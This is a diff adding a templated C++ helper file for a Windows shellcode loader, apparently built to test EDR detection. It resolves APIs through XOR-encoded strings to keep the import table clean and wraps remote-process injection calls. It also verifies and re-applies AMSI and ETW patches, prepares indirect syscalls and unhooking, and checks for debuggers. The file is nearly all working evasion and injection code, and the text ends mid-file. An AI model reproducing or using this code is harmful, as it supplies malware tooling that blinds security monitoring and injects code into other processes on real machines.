@@ -1,0 +1,601 @@
+// Common utility functions shared across all slots
+// This template is included in base_slot_template.cpp.j2 to avoid function conflicts
+
+#ifndef DBG
+  #ifndef WATF_DEBUG
+  #define WATF_DEBUG 1
+  #endif
+
+  #if WATF_DEBUG
+    #define DBG(...) do { printf(__VA_ARGS__); fflush(stdout); } while(0)
+  #else
+    #define DBG(...) do { } while(0)
+  #endif
+#endif
+
+#include <windows.h>
+#include <stdio.h>
+#include <tlhelp32.h>
+#include <stdlib.h>
+#include <string.h>
+#include <winternl.h>   // PPEB / PEB.BeingDebugged
+#include <intrin.h>     // __readgsqword / __readfsdword
+
+#ifdef _MSC_VER
+#pragma comment(lib, "user32.lib")
+#pragma comment(lib, "advapi32.lib")
+#endif
+
+// Payload Context - Shared state between all slots
+// ============================================================
+// Modular Operation Primitives (Domain-Neutral Abstraction)
+// ============================================================
+typedef LPVOID (*fn_alloc_buffer)(HANDLE hProcess, SIZE_T size, DWORD protect);
+typedef BOOL (*fn_write_buffer)(HANDLE hProcess, LPVOID targetAddr, LPCVOID buffer, SIZE_T size);
+typedef BOOL (*fn_protect_buffer)(HANDLE hProcess, LPVOID targetAddr, SIZE_T size, DWORD newProtect, DWORD* oldProtect);
+typedef HANDLE (*fn_spawn_thread)(HANDLE hProcess, LPVOID startRoutine, LPVOID param);
+typedef HANDLE (*fn_open_target)(DWORD access, DWORD pid);
+typedef LPVOID (*fn_alloc_local)(SIZE_T size, DWORD protect);
+typedef BOOL (*fn_free_buffer)(HANDLE hProcess, LPVOID targetAddr);
+typedef BOOL (*fn_free_local)(LPVOID addr);
+typedef BOOL (*fn_read_buffer)(HANDLE hProcess, LPCVOID sourceAddr, LPVOID buffer, SIZE_T size);
+typedef LPVOID (*fn_alloc_buffer_at)(HANDLE hProcess, LPVOID baseAddr, SIZE_T size, DWORD protect);
+typedef LONG  (*fn_nt_unmap_view)(HANDLE hProcess, PVOID baseAddress);
+typedef LONG  (*fn_nt_query_info_process)(HANDLE hProcess, DWORD infoClass, PVOID buf, ULONG bufLen, PULONG retLen);
+
+typedef struct {
+    // === Core state ===
+    unsigned char* shellcode;
+    size_t shellcode_size;
+    bool ready;
+
+    // === Domain-Neutral Modular Operation Primitives ===
+    fn_alloc_buffer alloc_buffer;
+    fn_write_buffer write_buffer;
+    fn_protect_buffer protect_buffer;
+    fn_spawn_thread spawn_thread;
+    fn_open_target open_target;
+    fn_alloc_local alloc_local;
+    fn_free_buffer free_buffer;
+    fn_free_local free_local;
+    fn_read_buffer read_buffer;
+    fn_alloc_buffer_at alloc_buffer_at;
+    fn_nt_unmap_view nt_unmap_view;
+    fn_nt_query_info_process nt_query_info_process;
+
+    // === SLOT_3 → SLOT_4 shared state ===
+    // SLOT_3_01: Indirect syscall setup
+    bool indirect_syscall_ready;
+    void* syscall_gadget;           // "syscall;ret" address in ntdll
+    DWORD ssn_alloc;                // NtAllocateVirtualMemory SSN
+    DWORD ssn_write;                // NtWriteVirtualMemory SSN
+    DWORD ssn_thread;               // NtCreateThreadEx SSN
+    DWORD ssn_protect;              // NtProtectVirtualMemory SSN
+
+    // SLOT_3_02: Direct syscall (SysWhispers2) - no shared state, just flag
+    bool direct_syscall_ready;
+
+    // SLOT_3_03: Unhooking
+    bool ntdll_unhooked;
+    bool iat_unhooked;
+
+    // SLOT_3_04: Call stack spoofing (SilentMoonwalk DESYNC)
+    bool spoof_ready;
+
+    // SLOT_2 -> SLOT_3 handoff: which telemetry patches are active.
+    // SLOT_3_03 unhooking restores ntdll .text from disk which wipes these
+    // patches; it re-applies them via reapply_etw_patches()/reapply_amsi_patch().
+    bool etw_patched;
+    bool amsi_patched;
+
+    // === Stage success flags for checkpoint validation ===
+    bool stage_2_ok;
+    bool stage_3_ok;
+    bool stage_4_ok;
+    // "not_attempted" flags: stage chạy nhưng KHÔNG có evasion nào được áp dụng
+    // (vanilla). Phân biệt trung thực SKIPPED vs FAILED — SKIPPED là fact về
+    // instrumentation, FAILED nghĩa là tactic thật đã thử và thất bại.
+    bool stage_2_skipped;
+    bool stage_3_skipped;
+    bool stage_4_skipped;
+    bool sandbox_detected;
+    bool debugger_detected;
+} PayloadContext;
+
+// Dynamic API Resolver Helpers (No Plaintext Strings in Binary)
+static inline void decode_str_simple(char* dst, const unsigned char* src, size_t len, unsigned char k) {
+    for (size_t i = 0; i < len; i++) {
+        dst[i] = (char)(src[i] ^ k);
+    }
+    dst[len] = '\0';
+}
+
+// Resolve an exported function from an already-loaded module handle.
+// enc_func is XOR-encoded with key 0x5B (same scheme as resolve_core_api).
+static inline FARPROC resolve_api_from_module(HMODULE hMod, const unsigned char* enc_func, size_t func_len) {
+    if (!hMod || func_len == 0 || func_len >= 64) return NULL;
+    char s_func[64];
+    decode_str_simple(s_func, enc_func, func_len, 0x5B);
+    return GetProcAddress(hMod, s_func);
+}
+
+// Resolve "<dll>.dll" module handle from an XOR-encoded (key 0x5B) DLL name,
+// loading it if not already present. Returns NULL on failure.
+static inline HMODULE resolve_module_handle(const unsigned char* enc_dll, size_t dll_len) {
+    if (!enc_dll || dll_len == 0 || dll_len >= 32) return NULL;
+    char s_dll[32];
+    decode_str_simple(s_dll, enc_dll, dll_len, 0x5B);
+    HMODULE hMod = GetModuleHandleA(s_dll);
+    if (!hMod) hMod = LoadLibraryA(s_dll);
+    return hMod;
+}
+
+// Resolve an API from a specific (possibly non-kernel32) DLL.
+// Both DLL name and function name are XOR-encoded with key 0x5B.
+static inline FARPROC resolve_api_from_dll(const unsigned char* enc_dll, size_t dll_len,
+                                           const unsigned char* enc_func, size_t func_len) {
+    HMODULE hMod = resolve_module_handle(enc_dll, dll_len);
+    if (!hMod) return NULL;
+    return resolve_api_from_module(hMod, enc_func, func_len);
+}
+
+static inline FARPROC resolve_core_api(const unsigned char* enc_func, size_t func_len) {
+    const unsigned char enc_k32[] = { 0x30, 0x3e, 0x29, 0x35, 0x3e, 0x37, 0x68, 0x69, 0x75, 0x3f, 0x37, 0x37 }; // kernel32.dll
+    HMODULE hMod = resolve_module_handle(enc_k32, sizeof(enc_k32));
+    if (!hMod) return NULL;
+    return resolve_api_from_module(hMod, enc_func, func_len);
+}
+
+// Verify AMSI patch THỰC SỰ có hiệu lực — không chỉ "patch function trả TRUE".
+// Cơ chế: (1) amsi.dll chưa load -> không có gì để bypass -> PASS
+//         (2) check patch signature tại AmsiScanBuffer (xor eax,eax;ret hoặc mov eax,imm;ret)
+//         (3) gọi stub với NULL args — AN TOÀN vì signature đã xác nhận là stub
+//             (patch của ta bỏ qua mọi tham số), chấp nhận S_OK hoặc 0x80070057.
+// Trả FALSE nếu signature không khớp -> patch thất bại -> stage_2_ok=false.
+static inline BOOL verify_amsi_bypass(void) {
+    const unsigned char enc_amsi_dll[] = { 0x3a, 0x36, 0x28, 0x32, 0x75, 0x3f, 0x37, 0x37 }; // amsi.dll
+    const unsigned char enc_amsi_scan[] = { 0x1a, 0x36, 0x28, 0x32, 0x08, 0x38, 0x3a, 0x35, 0x19, 0x2e, 0x3d, 0x3d, 0x3e, 0x29 }; // AmsiScanBuffer
+
+    char s_dll[32];
+    decode_str_simple(s_dll, enc_amsi_dll, sizeof(enc_amsi_dll), 0x5B);
+    HMODULE amsi = GetModuleHandleA(s_dll); // KHÔNG LoadLibrary — module phải đã load sẵn
+    if (!amsi) {
+        DBG("[DEBUG] AMSI verify: amsi.dll not loaded - pass\n");
+        return TRUE;
+    }
+
+    FARPROC ptr = resolve_api_from_module(amsi, enc_amsi_scan, sizeof(enc_amsi_scan));
+    if (!ptr) {
+        DBG("[DEBUG] AMSI verify: AmsiScanBuffer not resolved - FAIL\n");
+        return FALSE;
+    }
+
+    BYTE* p = (BYTE*)ptr;
+    BOOL patched = FALSE;
+    if (p[0] == 0x33 && p[1] == 0xC0 && p[2] == 0xC3) {
+        patched = TRUE; // xor eax,eax; ret
+    } else if (p[0] == 0xB8) {
+        for (int i = 1; i <= 5; i++) {
+            if (p[i] == 0xC3) { patched = TRUE; break; } // mov eax,imm32; ret
+        }
+    }
+    if (!patched) {
+        DBG("[DEBUG] AMSI verify: no patch signature at AmsiScanBuffer - FAIL\n");
+        return FALSE;
+    }
+
+    typedef HRESULT (WINAPI *pfnAmsiScan)(void*, void*, ULONG, const wchar_t*, void*, ULONG*);
+    HRESULT hr = ((pfnAmsiScan)ptr)(NULL, NULL, 0, NULL, NULL, NULL);
+    DBG("[DEBUG] AMSI verify: stub call hr=0x%08lX\n", (unsigned long)hr);
+    return (hr == S_OK) || ((ULONG)hr == 0x80070057UL);
+}
+
+{% if slot_1 == "SLOT_1_00_raw" %}
+// Baseline Mode: Intentionally use direct Win32 imports to test EDR static heuristic catching
+static inline LPVOID default_alloc_buffer(HANDLE hProcess, SIZE_T size, DWORD protect) {
+    return VirtualAllocEx(hProcess, NULL, size, MEM_COMMIT | MEM_RESERVE, protect);
+}
+static inline BOOL default_write_buffer(HANDLE hProcess, LPVOID targetAddr, LPCVOID buffer, SIZE_T size) {
+    SIZE_T written = 0;
+    return WriteProcessMemory(hProcess, targetAddr, buffer, size, &written);
+}
+static inline BOOL default_protect_buffer(HANDLE hProcess, LPVOID targetAddr, SIZE_T size, DWORD newProtect, DWORD* oldProtect) {
+    return VirtualProtectEx(hProcess, targetAddr, size, newProtect, oldProtect);
+}
+static inline HANDLE default_spawn_thread(HANDLE hProcess, LPVOID startRoutine, LPVOID param) {
+    return CreateRemoteThread(hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)startRoutine, param, 0, NULL);
+}
+static inline HANDLE default_open_target(DWORD access, DWORD pid) {
+    return OpenProcess(access, FALSE, pid);
+}
+static inline LPVOID default_alloc_local(SIZE_T size, DWORD protect) {
+    return VirtualAlloc(NULL, size, MEM_COMMIT | MEM_RESERVE, protect);
+}
+static inline BOOL default_free_buffer(HANDLE hProcess, LPVOID targetAddr) {
+    return VirtualFreeEx(hProcess, targetAddr, 0, MEM_RELEASE);
+}
+static inline BOOL default_free_local(LPVOID addr) {
+    return VirtualFree(addr, 0, MEM_RELEASE);
+}
+static inline BOOL default_read_buffer(HANDLE hProcess, LPCVOID sourceAddr, LPVOID buffer, SIZE_T size) {
+    SIZE_T read = 0;
+    return ReadProcessMemory(hProcess, sourceAddr, buffer, size, &read) && read == size;
+}
+static inline LPVOID default_alloc_buffer_at(HANDLE hProcess, LPVOID baseAddr, SIZE_T size, DWORD protect) {
+    return VirtualAllocEx(hProcess, baseAddr, size, MEM_COMMIT | MEM_RESERVE, protect);
+}
+
+{% else %}
+// Evolved Mode: Dynamically resolved function wrappers (IAT completely clean)
+typedef LPVOID (WINAPI* pfn_va_ex)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL (WINAPI* pfn_wpm)(HANDLE, LPVOID, LPCVOID, SIZE_T, SIZE_T*);
+typedef BOOL (WINAPI* pfn_vp_ex)(HANDLE, LPVOID, SIZE_T, DWORD, PDWORD);
+typedef HANDLE (WINAPI* pfn_crt)(HANDLE, LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+typedef HANDLE (WINAPI* pfn_op)(DWORD, BOOL, DWORD);
+typedef LPVOID (WINAPI* pfn_va)(LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL (WINAPI* pfn_vf_ex)(HANDLE, LPVOID, SIZE_T, DWORD);
+typedef BOOL (WINAPI* pfn_vf)(LPVOID, SIZE_T, DWORD);
+typedef BOOL (WINAPI* pfn_rpm)(HANDLE, LPCVOID, LPVOID, SIZE_T, SIZE_T*);
+
+static inline BOOL default_read_buffer(HANDLE hProcess, LPCVOID sourceAddr, LPVOID buffer, SIZE_T size) {
+    const unsigned char enc_rpm[] = { 0x09, 0x3E, 0x3A, 0x3F, 0x0B, 0x29, 0x34, 0x38, 0x3E, 0x28, 0x28, 0x16, 0x3E, 0x36, 0x34, 0x29, 0x22 }; // ReadProcessMemory
+    pfn_rpm fn = (pfn_rpm)resolve_core_api(enc_rpm, sizeof(enc_rpm));
+    SIZE_T read = 0;
+    return fn ? fn(hProcess, sourceAddr, buffer, size, &read) && read == size : FALSE;
+}
+static inline LPVOID default_alloc_buffer_at(HANDLE hProcess, LPVOID baseAddr, SIZE_T size, DWORD protect) {
+    const unsigned char enc_va_ex[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x1a, 0x37, 0x37, 0x34, 0x38, 0x1e, 0x23 }; // VirtualAllocEx
+    pfn_va_ex fn = (pfn_va_ex)resolve_core_api(enc_va_ex, sizeof(enc_va_ex));
+    return fn ? fn(hProcess, baseAddr, size, MEM_COMMIT | MEM_RESERVE, protect) : NULL;
+}
+
+static inline LPVOID default_alloc_buffer(HANDLE hProcess, SIZE_T size, DWORD protect) {
+    const unsigned char enc_va_ex[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x1a, 0x37, 0x37, 0x34, 0x38, 0x1e, 0x23 }; // VirtualAllocEx
+    pfn_va_ex fn = (pfn_va_ex)resolve_core_api(enc_va_ex, sizeof(enc_va_ex));
+    return fn ? fn(hProcess, NULL, size, MEM_COMMIT | MEM_RESERVE, protect) : NULL;
+}
+static inline BOOL default_write_buffer(HANDLE hProcess, LPVOID targetAddr, LPCVOID buffer, SIZE_T size) {
+    const unsigned char enc_wpm[] = { 0x0c, 0x29, 0x32, 0x2f, 0x3e, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x16, 0x3e, 0x36, 0x34, 0x29, 0x22 }; // WriteProcessMemory
+    pfn_wpm fn = (pfn_wpm)resolve_core_api(enc_wpm, sizeof(enc_wpm));
+    SIZE_T written = 0;
+    return fn ? fn(hProcess, targetAddr, buffer, size, &written) : FALSE;
+}
+static inline BOOL default_protect_buffer(HANDLE hProcess, LPVOID targetAddr, SIZE_T size, DWORD newProtect, DWORD* oldProtect) {
+    const unsigned char enc_vp_ex[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f, 0x1e, 0x23 }; // VirtualProtectEx
+    pfn_vp_ex fn = (pfn_vp_ex)resolve_core_api(enc_vp_ex, sizeof(enc_vp_ex));
+    return fn ? fn(hProcess, targetAddr, size, newProtect, oldProtect) : FALSE;
+}
+static inline HANDLE default_spawn_thread(HANDLE hProcess, LPVOID startRoutine, LPVOID param) {
+    const unsigned char enc_crt[] = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x09, 0x3e, 0x36, 0x34, 0x2f, 0x3e, 0x0f, 0x33, 0x29, 0x3e, 0x3a, 0x3f }; // CreateRemoteThread
+    pfn_crt fn = (pfn_crt)resolve_core_api(enc_crt, sizeof(enc_crt));
+    return fn ? fn(hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)startRoutine, param, 0, NULL) : NULL;
+}
+static inline HANDLE default_open_target(DWORD access, DWORD pid) {
+    const unsigned char enc_op[] = { 0x14, 0x2b, 0x3e, 0x35, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28 }; // OpenProcess
+    pfn_op fn = (pfn_op)resolve_core_api(enc_op, sizeof(enc_op));
+    return fn ? fn(access, FALSE, pid) : NULL;
+}
+static inline LPVOID default_alloc_local(SIZE_T size, DWORD protect) {
+    const unsigned char enc_va[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x1a, 0x37, 0x37, 0x34, 0x38 }; // VirtualAlloc
+    pfn_va fn = (pfn_va)resolve_core_api(enc_va, sizeof(enc_va));
+    return fn ? fn(NULL, size, MEM_COMMIT | MEM_RESERVE, protect) : NULL;
+}
+static inline BOOL default_free_buffer(HANDLE hProcess, LPVOID targetAddr) {
+    const unsigned char enc_vf_ex[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x1d, 0x29, 0x3e, 0x3e, 0x1e, 0x23 }; // VirtualFreeEx
+    pfn_vf_ex fn = (pfn_vf_ex)resolve_core_api(enc_vf_ex, sizeof(enc_vf_ex));
+    return fn ? fn(hProcess, targetAddr, 0, MEM_RELEASE) : FALSE;
+}
+static inline BOOL default_free_local(LPVOID addr) {
+    const unsigned char enc_vf[] = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x1d, 0x29, 0x3e, 0x3e }; // VirtualFree
+    pfn_vf fn = (pfn_vf)resolve_core_api(enc_vf, sizeof(enc_vf));
+    return fn ? fn(addr, 0, MEM_RELEASE) : FALSE;
+}
+{% endif %}
+
+// Initialize payload context
+void init_payload_context(PayloadContext* ctx) {
+    memset(ctx, 0, sizeof(PayloadContext));
+    ctx->shellcode = NULL;
+    ctx->shellcode_size = 0;
+    ctx->ready = false;
+
+    // Gán các con trỏ hàm (Dù là Baseline hay Evolved đều map vào đây)
+    ctx->alloc_buffer = default_alloc_buffer;
+    ctx->write_buffer = default_write_buffer;
+    ctx->protect_buffer = default_protect_buffer;
+    ctx->spawn_thread = default_spawn_thread;
+    ctx->open_target = default_open_target;
+    ctx->alloc_local = default_alloc_local;
+    ctx->free_buffer = default_free_buffer;
+    ctx->free_local = default_free_local;
+    ctx->read_buffer = default_read_buffer;
+    ctx->alloc_buffer_at = default_alloc_buffer_at;
+
+    // NT native primitives - default resolved from ntdll (encoded, no plaintext).
+    // Slot 3 (syscall/unhooking) may override these pointers later.
+    {
+        const unsigned char enc_ntdll2[] = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 }; // ntdll.dll
+        const unsigned char enc_ntuvs[]  = { 0x15, 0x2f, 0x0e, 0x35, 0x36, 0x3a, 0x2b, 0x0d, 0x32, 0x3e, 0x2c, 0x14, 0x3d, 0x08, 0x3e, 0x38, 0x2f, 0x32, 0x34, 0x35 }; // NtUnmapViewOfSection
+        const unsigned char enc_ntqip2[] = { 0x15, 0x2f, 0x0a, 0x2e, 0x3e, 0x29, 0x22, 0x12, 0x35, 0x3d, 0x34, 0x29, 0x36, 0x3a, 0x2f, 0x32, 0x34, 0x35, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28 }; // NtQueryInformationProcess
+        HMODULE hNt = resolve_module_handle(enc_ntdll2, sizeof(enc_ntdll2));
+        ctx->nt_unmap_view = hNt ? (fn_nt_unmap_view)resolve_api_from_module(hNt, enc_ntuvs, sizeof(enc_ntuvs)) : NULL;
+        ctx->nt_query_info_process = hNt ? (fn_nt_query_info_process)resolve_api_from_module(hNt, enc_ntqip2, sizeof(enc_ntqip2)) : NULL;
+    }
+
+    ctx->stage_2_ok = false;
+    ctx->stage_3_ok = false;
+    ctx->stage_4_ok = false;
+    ctx->stage_2_skipped = false;
+    ctx->stage_3_skipped = false;
+    ctx->stage_4_skipped = false;
+    ctx->sandbox_detected = false;
+    ctx->debugger_detected = false;
+    ctx->indirect_syscall_ready = false;
+    ctx->syscall_gadget = NULL;
+    ctx->ssn_alloc = 0;
+    ctx->ssn_write = 0;
+    ctx->ssn_thread = 0;
+    ctx->ssn_protect = 0;
+    ctx->direct_syscall_ready = false;
+    ctx->ntdll_unhooked = false;
+    ctx->iat_unhooked = false;
+    ctx->spoof_ready = false;
+    ctx->etw_patched = false;
+    ctx->amsi_patched = false;
+}
+
+// Cleanup payload context
+void cleanup_payload_context(PayloadContext* ctx) {
+    if (ctx->shellcode) {
+        // SỬ DỤNG CON TRỎ HÀM (Clean IAT) thay vì gọi trực tiếp VirtualFree
+        if (ctx->free_local) {
+            ctx->free_local(ctx->shellcode);
+        } else {
+            free(ctx->shellcode); // Fallback an toàn nếu con trỏ hàm chưa được gán
+        }
+        ctx->shellcode = NULL;
+    }
+    ctx->shellcode_size = 0;
+    ctx->ready = false;
+    ctx->stage_2_ok = false;
+    ctx->stage_3_ok = false;
+    ctx->stage_4_ok = false;
+    ctx->stage_2_skipped = false;
+    ctx->stage_3_skipped = false;
+    ctx->stage_4_skipped = false;
+    ctx->sandbox_detected = false;
+    ctx->debugger_detected = false;
+    ctx->indirect_syscall_ready = false;
+    ctx->syscall_gadget = NULL;
+    ctx->ssn_alloc = 0;
+    ctx->ssn_write = 0;
+    ctx->ssn_thread = 0;
+    ctx->ssn_protect = 0;
+    ctx->direct_syscall_ready = false;
+    ctx->ntdll_unhooked = false;
+    ctx->iat_unhooked = false;
+    ctx->spoof_ready = false;
+    ctx->etw_patched = false;
+    ctx->amsi_patched = false;
+    ctx->read_buffer = NULL;
+    ctx->alloc_buffer_at = NULL;
+    ctx->nt_unmap_view = NULL;
+    ctx->nt_query_info_process = NULL;
+}
+
+// Toolhelp snapshot APIs resolved dynamically (no IAT entries), cached statically.
+typedef HANDLE (WINAPI* pfn_ct32s)(DWORD, DWORD);
+typedef BOOL   (WINAPI* pfn_p32f)(HANDLE, LPPROCESSENTRY32);
+typedef BOOL   (WINAPI* pfn_p32n)(HANDLE, LPPROCESSENTRY32);
+
+static pfn_ct32s g_fn_ct32s = NULL;
+static pfn_p32f  g_fn_p32f  = NULL;
+static pfn_p32n  g_fn_p32n  = NULL;
+static int      g_toolhelp_resolved = 0;
+
+static void resolve_toolhelp(void) {
+    if (g_toolhelp_resolved) return;
+    g_toolhelp_resolved = 1;
+    const unsigned char enc_ct[] = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x0f, 0x34, 0x34, 0x37, 0x33, 0x3e, 0x37, 0x2b, 0x68, 0x69, 0x08, 0x35, 0x3a, 0x2b, 0x28, 0x33, 0x34, 0x2f }; // CreateToolhelp32Snapshot
+    const unsigned char enc_p32f[] = { 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x68, 0x69, 0x1d, 0x32, 0x29, 0x28, 0x2f }; // Process32First
+    const unsigned char enc_p32n[] = { 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x68, 0x69, 0x15, 0x3e, 0x23, 0x2f }; // Process32Next
+    g_fn_ct32s = (pfn_ct32s)resolve_core_api(enc_ct, sizeof(enc_ct));
+    g_fn_p32f  = (pfn_p32f)resolve_core_api(enc_p32f, sizeof(enc_p32f));
+    g_fn_p32n  = (pfn_p32n)resolve_core_api(enc_p32n, sizeof(enc_p32n));
+}
+
+// Get process ID by name (used by multiple Slot 4 tactics)
+DWORD get_process_id(const char* name) {
+    if (!name || !name[0]) return 0;
+    resolve_toolhelp();
+    HANDLE snap = g_fn_ct32s ? g_fn_ct32s(TH32CS_SNAPPROCESS, 0) : NULL;
+    if (!snap || snap == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32 pe;
+    pe.dwSize = sizeof(pe);
+    DWORD pid = 0;
+    if (g_fn_p32f && g_fn_p32f(snap, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, name) == 0) {
+                pid = pe.th32ProcessID;
+                break;
+            }
+        } while (g_fn_p32n && g_fn_p32n(snap, &pe));
+    }
+    CloseHandle(snap);
+    return pid;
+}
+
+// Get process id from an XOR-0x5B-encoded process name (Bảng D)
+DWORD get_process_id_enc(const unsigned char* enc_name, size_t len) {
+    if (!enc_name || len == 0 || len >= MAX_PATH) return 0;
+    char name[MAX_PATH];
+    decode_str_simple(name, enc_name, len, 0x5B);
+    return get_process_id(name);
+}
+
+// Open the FIRST accessible process matching `name`.
+// get_process_id() returns the first PID found, which may be a SYSTEM/protected
+// process we cannot open (ACCESS_DENIED) while a same-named user process exists.
+// This helper enumerates ALL matching PIDs and returns the first handle that
+// ctx->open_target can actually open. Returns NULL if none are accessible.
+HANDLE open_target_by_name(PayloadContext* ctx, const char* name, DWORD rights, DWORD* out_pid) {
+    if (!ctx || !ctx->open_target || !name || !name[0]) return NULL;
+    resolve_toolhelp();
+    HANDLE snap = g_fn_ct32s ? g_fn_ct32s(TH32CS_SNAPPROCESS, 0) : NULL;
+    if (!snap || snap == INVALID_HANDLE_VALUE) return NULL;
+    PROCESSENTRY32 pe;
+    pe.dwSize = sizeof(pe);
+    HANDLE hProc = NULL;
+    if (g_fn_p32f && g_fn_p32f(snap, &pe)) {
+        do {
+            if (_stricmp(pe.szExeFile, name) == 0) {
+                hProc = ctx->open_target(rights, pe.th32ProcessID);
+                if (hProc) {
+                    if (out_pid) *out_pid = pe.th32ProcessID;
+                    break;
+                }
+            }
+        } while (g_fn_p32n && g_fn_p32n(snap, &pe));
+    }
+    CloseHandle(snap);
+    return hProc;
+}
+
+// Same as open_target_by_name but accepts an XOR-0x5B-encoded process name.
+HANDLE open_target_by_name_enc(PayloadContext* ctx, const unsigned char* enc_name, size_t len,
+                               DWORD rights, DWORD* out_pid) {
+    if (!enc_name || len == 0 || len >= MAX_PATH) return NULL;
+    char name[MAX_PATH];
+    decode_str_simple(name, enc_name, len, 0x5B);
+    return open_target_by_name(ctx, name, rights, out_pid);
+}
+
+static BOOL contains_case_insensitive(const char* haystack, const char* needle) {
+    if (!haystack || !needle) return FALSE;
+    size_t hn = strlen(haystack), nn = strlen(needle);
+    if (nn == 0) return FALSE;
+    if (nn > hn) return FALSE;
+    for (size_t i = 0; i <= hn - nn; i++) {
+        if (_strnicmp(haystack + i, needle, nn) == 0) return TRUE;
+    }
+    return FALSE;
+}
+
+// Anti-Analysis: Check if debugger is attached (multi-vector check)
+BOOL check_debugger() {
+    if (IsDebuggerPresent()) return TRUE;
+    BOOL remote = FALSE;
+    CheckRemoteDebuggerPresent(GetCurrentProcess(), &remote);
+    if (remote) return TRUE;
+
+    // Kernel debug port, flags, and object handle checks via NtQueryInformationProcess
+    typedef NTSTATUS (NTAPI *pNtQIP)(HANDLE, DWORD, PVOID, ULONG, PULONG);
+    const unsigned char enc_ntdll[] = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 }; // ntdll.dll
+    const unsigned char enc_ntqip[] = { 0x15, 0x2f, 0x0a, 0x2e, 0x3e, 0x29, 0x22, 0x12, 0x35, 0x3d, 0x34, 0x29, 0x36, 0x3a, 0x2f, 0x32, 0x34, 0x35, 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28 }; // NtQueryInformationProcess
+    HMODULE hNtdll = resolve_module_handle(enc_ntdll, sizeof(enc_ntdll));
+    if (hNtdll) {
+        pNtQIP fnNtQIP = (pNtQIP)resolve_api_from_module(hNtdll, enc_ntqip, sizeof(enc_ntqip));
+        if (fnNtQIP) {
+            DWORD_PTR dbgPort = 0;
+            DWORD dbgFlags = 0;
+            HANDLE hDbgObj = NULL;
+            // ProcessDebugPort (7)
+            if (fnNtQIP(GetCurrentProcess(), 7, &dbgPort, sizeof(dbgPort), NULL) == 0 && dbgPort != 0) return TRUE;
+            // ProcessDebugFlags (0x1F) - 0 means being debugged
+            if (fnNtQIP(GetCurrentProcess(), 0x1F, &dbgFlags, sizeof(dbgFlags), NULL) == 0 && dbgFlags == 0) return TRUE;
+            // ProcessDebugObjectHandle (0x1E)
+            if (fnNtQIP(GetCurrentProcess(), 0x1E, &hDbgObj, sizeof(hDbgObj), NULL) == 0 && hDbgObj != NULL) return TRUE;
+        }
+    }
+
+    // Hardware breakpoint registers (DR0-DR3) check
+    CONTEXT c;
+    memset(&c, 0, sizeof(c));
+    c.ContextFlags = CONTEXT_DEBUG_REGISTERS;
+    if (GetThreadContext(GetCurrentThread(), &c)) {
+        if (c.Dr0 || c.Dr1 || c.Dr2 || c.Dr3) return TRUE;
+    }
+
+    return FALSE;
+}
+
+// ============================================================
+// ETW/AMSI re-patch helpers (SLOT_2 -> SLOT_3_03 handoff)
+// SLOT_3_03 unhooking restores ntdll .text from disk, wiping any ETW
+// patches applied in Slot 2. These helpers re-apply the standard
+// "mov eax,0; ret" (ETW) and "mov eax,0x80070057; ret" (AMSI) stubs.
+// ============================================================
+typedef BOOL (WINAPI *pfnVP_local)(LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL (WINAPI *pfnFIC_local)(HANDLE, LPCVOID, SIZE_T);
+
+static BOOL patch_bytes_local(FARPROC ptr, const BYTE* patch, SIZE_T len) {
+    if (!ptr || !patch || len == 0) return FALSE;
+    const unsigned char enc_vp[]  = { 0x0d, 0x32, 0x29, 0x2f, 0x2e, 0x3a, 0x37, 0x0b, 0x29, 0x34, 0x2f, 0x3e, 0x38, 0x2f };
+    const unsigned char enc_fic[] = { 0x1d, 0x37, 0x2e, 0x28, 0x33, 0x12, 0x35, 0x28, 0x2f, 0x29, 0x2e, 0x38, 0x2f, 0x32, 0x34, 0x35, 0x18, 0x3a, 0x38, 0x33, 0x3e };
+    pfnVP_local  fnVP  = (pfnVP_local)resolve_core_api(enc_vp, sizeof(enc_vp));
+    pfnFIC_local fnFIC = (pfnFIC_local)resolve_core_api(enc_fic, sizeof(enc_fic));
+    if (!fnVP) return FALSE;
+    DWORD old = 0;
+    if (!fnVP((LPVOID)ptr, len, PAGE_EXECUTE_READWRITE, &old)) return FALSE;
+    memcpy((void*)ptr, patch, len);
+    fnVP((LPVOID)ptr, len, old, &old);
+    if (fnFIC) fnFIC(GetCurrentProcess(), (LPCVOID)ptr, len);
+    return TRUE;
+}
+
+// Patch one exported function inside a (possibly non-kernel32) DLL.
+// dll_enc/func_enc are XOR-0x5B encoded names.
+static BOOL patch_dll_func_ret(const unsigned char* dll_enc, size_t dll_len,
+                               const unsigned char* func_enc, size_t func_len,
+                               const BYTE* patch, SIZE_T patch_len) {
+    HMODULE hMod = resolve_module_handle(dll_enc, dll_len);
+    if (!hMod) return FALSE;
+    FARPROC ptr = resolve_api_from_module(hMod, func_enc, func_len);
+    return patch_bytes_local(ptr, patch, patch_len);
+}
+
+// Re-apply all ETW userland patches that Slot 2 variants may have set.
